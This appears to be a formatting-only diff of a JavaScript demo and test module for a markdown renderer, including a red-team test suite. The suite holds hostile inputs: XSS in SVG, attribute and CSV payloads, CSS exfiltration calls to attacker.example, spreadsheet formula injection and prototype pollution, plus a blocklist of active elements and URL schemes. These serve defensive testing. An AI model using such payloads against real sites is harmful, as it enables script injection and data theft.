@@ -80,8 +80,8 @@ export function showDiagnostics(ul, diags) {
       : diags.map((d) =>
           h('li', {
             textContent: `line ${d.line + 1}${d.nodeId ? ` [${d.nodeId}]` : ''}: ${d.code}: ${d.message}`,
-          }),
-        )),
+          })
+        ))
   );
 }
 
@@ -107,7 +107,8 @@ export function fmtBytes(n) {
 export function toBase64(text) {
   const bytes = utf8.encode(text);
   let s = '';
-  for (let i = 0; i < bytes.length; i += 0x8000) s += String.fromCharCode(...bytes.subarray(i, i + 0x8000));
+  for (let i = 0; i < bytes.length; i += 0x8000)
+    s += String.fromCharCode(...bytes.subarray(i, i + 0x8000));
   return btoa(s).replace(/.{76}/g, '$&\n').trim();
 }
 
@@ -147,7 +148,14 @@ export function initChrome() {
  * Wire up a standard live-editable demo pair (source textarea + mount() view)
  * with all rich sandbox handlers enabled.
  */
-export async function mountEditableDemo({ editorId, viewId, resetId, timeId, source, allowOrigins = [] }) {
+export async function mountEditableDemo({
+  editorId,
+  viewId,
+  resetId,
+  timeId,
+  source,
+  allowOrigins = [],
+}) {
   const editor = $(editorId);
   const viewEl = $(viewId);
   const timeEl = timeId ? document.getElementById(timeId) : null;
@@ -175,7 +183,7 @@ export async function mountEditableDemo({ editorId, viewId, resetId, timeId, sou
     'input',
     debounce(() => {
       void apply(editor.value);
-    }, 250),
+    }, 250)
   );
 
   if (resetId) {
@@ -197,12 +205,14 @@ export async function mountEditableDemo({ editorId, viewId, resetId, timeId, sou
 
 // ================================================================ shared red-team suite
 
-const ACTIVE_SELECTOR = 'script, iframe, frame, frameset, object, embed, applet, base, meta, link, form, portal';
+const ACTIVE_SELECTOR =
+  'script, iframe, frame, frameset, object, embed, applet, base, meta, link, form, portal';
 const BAD_URL = /^(javascript|vbscript|data:text\/html|data:application\/xhtml)/;
 
 const noActiveElements = (root) => root.querySelectorAll(ACTIVE_SELECTOR).length === 0;
 function noHandlers(root) {
-  for (const el of root.querySelectorAll('*')) for (const a of el.attributes) if (/^on/i.test(a.name)) return false;
+  for (const el of root.querySelectorAll('*'))
+    for (const a of el.attributes) if (/^on/i.test(a.name)) return false;
   return true;
 }
 function safeUrls(root) {
@@ -271,24 +281,34 @@ A tracking pixel in image syntax: ![pixel](https://attacker.example/pixel.png?wh
 `,
     checks: [
       ...STD,
-      ['The honest link survives', (root) => root.querySelector('a[href^="https://commonmark.org"]') !== null],
+      [
+        'The honest link survives',
+        (root) => root.querySelector('a[href^="https://commonmark.org"]') !== null,
+      ],
     ],
   },
   {
     title: 'An SVG with ideas',
-    threat: 'onload, an inline script, a javascript: link and a foreignObject iframe, all in one image.',
+    threat:
+      'onload, an inline script, a javascript: link and a foreignObject iframe, all in one image.',
     src: `<<<BADGE type="image/svg+xml" title="A hostile SVG"
 <svg xmlns="http://www.w3.org/2000/svg" width="120" height="60" onload="alert('onload')"><script>alert('script')</script><a href="javascript:alert('link')"><rect width="120" height="60" rx="10" fill="#b4441c"/></a><foreignObject width="120" height="60"><iframe xmlns="http://www.w3.org/1999/xhtml" src="https://attacker.example/"></iframe></foreignObject></svg>
 BADGE
 `,
     checks: [
       ...STD,
-      ['Drawn through <img>, not inlined', (root) => root.querySelector('img') !== null && root.querySelector('svg script, svg foreignObject') === null],
+      [
+        'Drawn through <img>, not inlined',
+        (root) =>
+          root.querySelector('img') !== null &&
+          root.querySelector('svg script, svg foreignObject') === null,
+      ],
     ],
   },
   {
     title: 'Attribute injection',
-    threat: 'A title and filename that try to close the tag they are written into, and an event handler as an attribute.',
+    threat:
+      'A title and filename that try to close the tag they are written into, and an event handler as an attribute.',
     src: `<<<NAME type="text/plain" title='"><img src=x onerror=alert(1)>' filename='"><script>alert(2)</script>.txt' onmouseover="alert(3)"
 The attributes above try to break out of the markup they end up in.
 NAME
@@ -297,7 +317,8 @@ NAME
   },
   {
     title: 'Payload leaks',
-    threat: 'Four broken resources, each carrying a canary. If a canary reaches the page, the payload leaked.',
+    threat:
+      'Four broken resources, each carrying a canary. If a canary reaches the page, the payload leaked.',
     src: `<<<NOTYPE title="No type"
 CANARY-NOTYPE-7f3a
 NOTYPE
@@ -323,7 +344,8 @@ BADJSON
   },
   {
     title: 'Terminator tricks',
-    threat: 'Near-miss terminators, an injected heading and a fake nested resource carrying a script.',
+    threat:
+      'Near-miss terminators, an injected heading and a fake nested resource carrying a script.',
     src: `<<<BOX type="text/plain" title="A payload that impersonates its surroundings"
 BOX only ends the block on a line of its own; BOXES and box are text.
 BOXES
@@ -338,16 +360,31 @@ This sentence comes after the resource.
 `,
     checks: [
       ...STD,
-      ['The injected heading stays text', (root) => [...root.querySelectorAll('h1,h2,h3,h4,h5,h6')].every((x) => !x.textContent.includes('Injected heading'))],
-      ['The resource ends at the right line', (root) => [...root.querySelectorAll('p')].some((p) => p.textContent.includes('This sentence comes after'))],
+      [
+        'The injected heading stays text',
+        (root) =>
+          [...root.querySelectorAll('h1,h2,h3,h4,h5,h6')].every(
+            (x) => !x.textContent.includes('Injected heading')
+          ),
+      ],
+      [
+        'The resource ends at the right line',
+        (root) =>
+          [...root.querySelectorAll('p')].some((p) =>
+            p.textContent.includes('This sentence comes after')
+          ),
+      ],
     ],
   },
   {
     title: 'Locked stays locked',
-    threat: 'An encrypted section, a remote image and a page to frame, rendered with async: true, the full pipeline.',
+    threat:
+      'An encrypted section, a remote image and a page to frame, rendered with async: true, the full pipeline.',
     async: true,
     src: async () => {
-      const ct = await encryptAge(SEALED_SECRET, 'correct horse battery staple', { workFactor: WORK_FACTOR });
+      const ct = await encryptAge(SEALED_SECRET, 'correct horse battery staple', {
+        workFactor: WORK_FACTOR,
+      });
       return `<<<SEALED type="text/markdown" encoding="base64 age" title="Sealed orders"
 ${ct}
 SEALED
@@ -364,13 +401,19 @@ FRAME
     checks: [
       ...STD,
       ['The plaintext never appears', absent(SEALED_SECRET)],
-      ['The sealed card still shows its title', (root) => root.textContent.includes('Sealed orders') || root.querySelector('[title="Sealed orders"]') !== null],
+      [
+        'The sealed card still shows its title',
+        (root) =>
+          root.textContent.includes('Sealed orders') ||
+          root.querySelector('[title="Sealed orders"]') !== null,
+      ],
       ['Nothing remote is loaded or framed', nothingRemote],
     ],
   },
   {
     title: 'CSS exfiltration',
-    threat: '@import, background images, attribute-selector leaks and a remote font, all aimed at attacker.example.',
+    threat:
+      '@import, background images, attribute-selector leaks and a remote font, all aimed at attacker.example.',
     src: `<<<EXFIL type="text/css" rel="stylesheet"
 @import url(https://attacker.example/steal.css);
 md2-document { background: url(https://attacker.example/seen.png); }
@@ -385,14 +428,19 @@ This document tries to phone home through its styles.
       [
         'No live style mentions attacker.example',
         (root) =>
-          [...root.querySelectorAll('style')].every((s) => !s.textContent.includes('attacker.example')) &&
-          [...root.querySelectorAll('[style]')].every((el) => !el.getAttribute('style').includes('attacker.example')),
+          [...root.querySelectorAll('style')].every(
+            (s) => !s.textContent.includes('attacker.example')
+          ) &&
+          [...root.querySelectorAll('[style]')].every(
+            (el) => !el.getAttribute('style').includes('attacker.example')
+          ),
       ],
     ],
   },
   {
     title: 'Hostile data',
-    threat: 'Markup and spreadsheet formulas inside CSV cells, and a script-closing string inside JSON.',
+    threat:
+      'Markup and spreadsheet formulas inside CSV cells, and a script-closing string inside JSON.',
     src: `<<<CELLS type="text/csv" title="A poisoned spreadsheet"
 Name,Comment
 <img src=x onerror=alert(1)>,"=HYPERLINK(""javascript:alert(2)"",""click"")"
@@ -403,7 +451,7 @@ CELLS
 {"name": "</script><script>alert(4)</script>", "__proto__": {"polluted": true}}
 RECORD
 `,
-    checks: [...STD, ['Object.prototype is not polluted', () => !({}).polluted]],
+    checks: [...STD, ['Object.prototype is not polluted', () => !{}.polluted]],
   },
 ];
 
@@ -415,7 +463,9 @@ export async function runRedTeamSuite() {
     try {
       const src = typeof a.src === 'function' ? await a.src() : a.src;
       const opts = { idPrefix: `rt${i}-` };
-      const html = a.async ? await marked.parse(src, { ...opts, async: true }) : marked.parse(src, opts);
+      const html = a.async
+        ? await marked.parse(src, { ...opts, async: true })
+        : marked.parse(src, opts);
       const frag = parseToFragment(html);
       const results = a.checks.map(([label, test]) => {
         let ok = false;
@@ -446,12 +496,32 @@ export function stressSource(n) {
       '',
       `Paragraph ${i} with **bold**, *emphasis*, \`code\` and [a link](https://commonmark.org/#${i}).`,
       '',
-      resource({ type: 'application/json', token: `J${i}`, title: `Record ${i}`, payload: JSON.stringify({ i, ok: i % 7 !== 0, tags: ['alpha', 'beta'], score: (i * 37) % 101 }) }),
+      resource({
+        type: 'application/json',
+        token: `J${i}`,
+        title: `Record ${i}`,
+        payload: JSON.stringify({
+          i,
+          ok: i % 7 !== 0,
+          tags: ['alpha', 'beta'],
+          score: (i * 37) % 101,
+        }),
+      }),
       '',
-      resource({ type: 'text/plain', encoding: 'base64', token: `B${i}`, payload: btoa(`row ${i}: hello from base64`) }),
+      resource({
+        type: 'text/plain',
+        encoding: 'base64',
+        token: `B${i}`,
+        payload: btoa(`row ${i}: hello from base64`),
+      }),
       '',
-      resource({ type: 'text/csv', token: `C${i}`, title: `Table ${i}`, payload: `k,v\na,${i}\nb,${i * 2}` }),
-      '',
+      resource({
+        type: 'text/csv',
+        token: `C${i}`,
+        title: `Table ${i}`,
+        payload: `k,v\na,${i}\nb,${i * 2}`,
+      }),
+      ''
     );
   }
   return parts.join('\n');
